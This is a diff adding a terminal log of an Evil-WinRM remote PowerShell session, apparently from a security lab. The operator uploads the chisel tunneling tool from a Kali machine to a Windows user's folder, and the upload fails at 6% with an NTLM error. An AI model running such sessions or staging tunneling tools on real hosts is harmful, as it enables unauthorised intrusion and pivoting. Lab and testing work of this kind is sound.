@@ -1,0 +1,55 @@
+                                        
+Evil-WinRM shell v4.1
+                                        
+Warning: Remote path completions is disabled due to ruby limitation: undefined method `quoting_detection_proc' for module Reline
+                                        
+Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion
+                                        
+Info: Establishing connection to remote endpoint
+                                        
+Info: Connection successful
+*Evil-WinRM* PS C:\Users\moeka\Documents> [?25l[1G[K[1G[0m*Evil-WinRM* PS C:\Users\moeka\Documents> [0m[?25h[43G[?25l[1G[K[?25h[1G*Evil-WinRM* PS C:\Users\moeka\Documents> upload /home/kali/tools/chisel.exe C:/Users/moeka/chisel.exe
+[1G                                        
+Info: Uploading /home/kali/tools/chisel.exe to C:\Users\moeka\chisel.exe
+Progress: 0% : |▒░░░░░░░░░░|          
+Progress: 0% : |▒░░░░░░░░░░|          
+Progress: 1% : |▒░░░░░░░░░░|          
+Progress: 1% : |▒░░░░░░░░░░|          
+Progress: 1% : |▒░░░░░░░░░░|          
+Progress: 1% : |▒░░░░░░░░░░|          
+Progress: 1% : |▒░░░░░░░░░░|          
+Progress: 1% : |▒░░░░░░░░░░|          
+Progress: 2% : |▒░░░░░░░░░░|          
+Progress: 2% : |▒░░░░░░░░░░|          
+Progress: 2% : |▒░░░░░░░░░░|          
+Progress: 2% : |▒░░░░░░░░░░|          
+Progress: 2% : |▒░░░░░░░░░░|          
+Progress: 2% : |▒░░░░░░░░░░|          
+Progress: 3% : |▒░░░░░░░░░░|          
+Progress: 3% : |▒░░░░░░░░░░|          
+Progress: 3% : |▒░░░░░░░░░░|          
+Progress: 3% : |▒░░░░░░░░░░|          
+Progress: 3% : |▒░░░░░░░░░░|          
+Progress: 3% : |▒░░░░░░░░░░|          
+Progress: 4% : |▒░░░░░░░░░░|          
+Progress: 4% : |▒░░░░░░░░░░|          
+Progress: 4% : |▒░░░░░░░░░░|          
+Progress: 4% : |▒░░░░░░░░░░|          
+Progress: 4% : |▒░░░░░░░░░░|          
+Progress: 4% : |▒░░░░░░░░░░|          
+Progress: 5% : |▒░░░░░░░░░░|          
+Progress: 5% : |▒░░░░░░░░░░|          
+Progress: 5% : |▒░░░░░░░░░░|          
+Progress: 5% : |▒░░░░░░░░░░|          
+Progress: 5% : |▒░░░░░░░░░░|          
+Progress: 5% : |▒░░░░░░░░░░|          
+Progress: 6% : |▒░░░░░░░░░░|          
+Progress: 6% : |▒░░░░░░░░░░|          
+Progress: 6% : |▒░░░░░░░░░░|          
+                                        
+Error: Upload failed. Check filenames or paths: Could not decrypt NTLM message. ().
+
+                                        
+Error: Connection timeout or error occurred: WinRM::WinRMHTTPTransportError - Could not decrypt NTLM message. ().
+                                        
+Warning: Cleaning up and exiting...
